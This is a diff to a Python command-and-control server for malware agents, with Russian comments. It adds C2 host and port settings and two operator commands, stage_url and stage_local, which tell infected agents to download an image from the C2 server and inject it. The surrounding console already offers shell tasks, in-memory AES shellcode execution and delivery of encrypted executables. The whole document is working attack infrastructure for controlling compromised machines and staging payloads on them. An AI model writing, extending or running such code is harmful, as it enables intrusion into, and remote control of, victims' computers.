@@ -9,6 +9,7 @@ import logging
 import uuid
 import signal
 import subprocess
+import shutil
 
 from Crypto.Cipher import AES
 from Crypto.Util.Padding import pad
@@ -29,6 +30,10 @@ IMAGE_FILE       = "test.jpg"
 CERT_FILE = "cert.pem"
 KEY_FILE  = "key.pem"
 USE_HTTPS = True
+
+# Хост/порт, который уходит клиенту в stage_local
+C2_HOST   = "192.168.0.104"
+C2_PORT   = 8443
 
 g_active_servers = []
 g_builds = []
@@ -126,7 +131,6 @@ def db_agent_create(agent_id: str, info: dict, ip: str):
             (agent_id, json.dumps(info or {}), now, now, ip)
         )
 
-# FIX: мержим info с уже сохранённым, не затираем пустым dict
 def db_agent_update(agent_id: str, info: dict = None, ip: str = None):
     now = int(time.time())
     with db_lock, db_connect() as conn:
@@ -468,12 +472,9 @@ def index():
     return '<html><body>It works!</body></html>'
 
 
-# FIX: собираем info_data из тех полей, которые реально шлёт агент
-# (RegisterAgent пишет их на верхнем уровне: ComputerName, UserName, IsAdministrator, version)
 def _extract_info(data: dict) -> dict:
     info = {}
 
-    # вариант 1: агент шлёт плоско (как сейчас в RegisterAgent)
     if data.get('ComputerName') is not None:
         info['host'] = data.get('ComputerName')
     if data.get('UserName') is not None:
@@ -483,15 +484,12 @@ def _extract_info(data: dict) -> dict:
     if data.get('version') is not None:
         info['version'] = data.get('version')
 
-    # вариант 2: агент когда-нибудь начнёт слать вложенный info{}
     nested = data.get('info')
     if isinstance(nested, dict):
-        # нормализуем ключи: host/user/admin/version
         if 'host' in nested:    info['host']    = nested['host']
         if 'user' in nested:    info['user']    = nested['user']
         if 'admin' in nested:   info['admin']   = 1 if nested['admin'] else 0
         if 'version' in nested: info['version'] = nested['version']
-        # fallback: если пришли старые ключи
         if 'ComputerName' in nested and 'host' not in info:
             info['host'] = nested['ComputerName']
         if 'UserName' in nested and 'user' not in info:
@@ -525,7 +523,6 @@ def registration():
     else:
         c_info(f'Переподключился: {agent_id} from {ip}')
 
-    # FIX: собираем и мержим info
     info_data = _extract_info(data)
     if info_data:
         db_agent_update(agent_id, info_data, ip)
@@ -581,6 +578,12 @@ def beacon():
                     print(f'    {C.YELLOW}└─ shellcode:{C.RESET} {blob_len} chars (AES)')
                 else:
                     print(f'    {C.RED}└─ shellcode: invalid format{C.RESET}')
+            elif 'stage_url' in t:
+                su = t['stage_url']
+                if isinstance(su, dict):
+                    print(f'    {C.YELLOW}└─ stage_url:{C.RESET} {su.get("url","?")}')
+                else:
+                    print(f'    {C.RED}└─ stage_url: invalid format{C.RESET}')
             elif 'exit' in t:
                 print(f'    {C.RED}└─ exit{C.RESET}')
 
@@ -665,7 +668,6 @@ def _print_agent_row(a):
     color = C.GREEN if age < 60 else (C.YELLOW if age < 300 else C.RED)
     adm_str = 'YES' if adm else 'no'
 
-    # ANSI ломает выравнивание, поэтому красим целые поля, а ширину считаем по «сырому» тексту
     host_s = str(host)[:20].ljust(20)
     user_s = str(user)[:18].ljust(18)
     ver_s  = str(ver)[:14].ljust(14)
@@ -834,6 +836,67 @@ def operator_console():
                 print(f'    {C.GREY}encrypted: {len(encrypted)} bytes{C.RESET}')
             except Exception as e:
                 c_err(f'ошибка: {e}')
+
+        elif cmd.startswith('stage_url '):
+            parts = cmd.split(' ', 2)
+            if len(parts) < 3:
+                c_warn('usage: stage_url <id> <url>')
+                continue
+            aid_arg = parts[1]
+            url = parts[2].strip()
+            aid = find_agent_by_prefix(aid_arg)
+            if not aid:
+                c_err(f'агент не найден: {aid_arg}')
+                continue
+            if not db_agent_exists(aid):
+                c_err(f'неизвестный агент: {aid}')
+                continue
+            if not (url.startswith('http://') or url.startswith('https://')):
+                c_warn('URL должен начинаться с http:// или https://')
+                continue
+            db_task_add(aid, {
+                'stage_url': {
+                    'url': url,
+                }
+            })
+            c_task(f'Stage-URL задача поставлена для {aid[:8]}...')
+            print(f'    {C.GREY}url: {url}{C.RESET}')
+
+        elif cmd.startswith('stage_local '):
+            parts = cmd.split(' ', 2)
+            if len(parts) < 3:
+                c_warn('usage: stage_local <id> <file.jpg>')
+                continue
+            aid_arg = parts[1]
+            img_file = parts[2]
+            aid = find_agent_by_prefix(aid_arg)
+            if not aid:
+                c_err(f'агент не найден: {aid_arg}')
+                continue
+            if not db_agent_exists(aid):
+                c_err(f'неизвестный агент: {aid}')
+                continue
+            if not os.path.exists(img_file):
+                c_err(f'файл не найден: {img_file}')
+                continue
+            try:
+                shutil.copyfile(img_file, IMAGE_FILE)
+            except Exception as e:
+                c_err(f'ошибка копирования: {e}')
+                continue
+
+            scheme = 'https' if USE_HTTPS else 'http'
+            port   = C2_PORT if USE_HTTPS else 8081
+            url    = f'{scheme}://{C2_HOST}:{port}/test.jpg'
+
+            db_task_add(aid, {
+                'stage_url': {
+                    'url': url,
+                }
+            })
+            c_task(f'Stage-LOCAL задача поставлена для {aid[:8]}...')
+            print(f'    {C.GREY}file: {img_file} -> {IMAGE_FILE}{C.RESET}')
+            print(f'    {C.GREY}url:  {url}{C.RESET}')
 
         elif cmd.startswith('exit '):
             aid_arg = cmd.split(' ', 1)[1].strip()
@@ -1023,6 +1086,8 @@ def operator_console():
   {C.CYAN}task <id> <cmd>{C.RESET}            — shell-задача С командой
   {C.CYAN}shellcode <id> <file.bin>{C.RESET}  — выполнить шеллкод в памяти (AES)
   {C.CYAN}exec <id> <file.exe>{C.RESET}       — зашифровать EXE (AES-CBC) и отправить агенту
+  {C.CYAN}stage_url <id> <url>{C.RESET}       — отправить URL картинки (клиент скачает и инжектит)
+  {C.CYAN}stage_local <id> <file.jpg>{C.RESET} — скопировать картинку в test.jpg и отправить URL
   {C.CYAN}exit <id>{C.RESET}                  — остановить агента
   {C.CYAN}results <id>{C.RESET}               — показать результаты
   {C.CYAN}del <id>{C.RESET}                   — удалить агента
@@ -1040,6 +1105,7 @@ def operator_console():
 ''')
         else:
             c_err(f'неизвестная команда: {cmd} (help — справка)')
+
 
 def auto_cleanup_thread():
     while True:
@@ -1077,6 +1143,8 @@ if __name__ == '__main__':
     c_info(f'DLL_FILE:         {DLL_FILE}')
     c_info(f'EXE_FILE:         {EXE_FILE}')
     c_info(f'IMAGE_FILE:       {IMAGE_FILE}')
+    c_info(f'C2_HOST:          {C2_HOST}')
+    c_info(f'C2_PORT:          {C2_PORT}')
 
     restore_listeners()
 
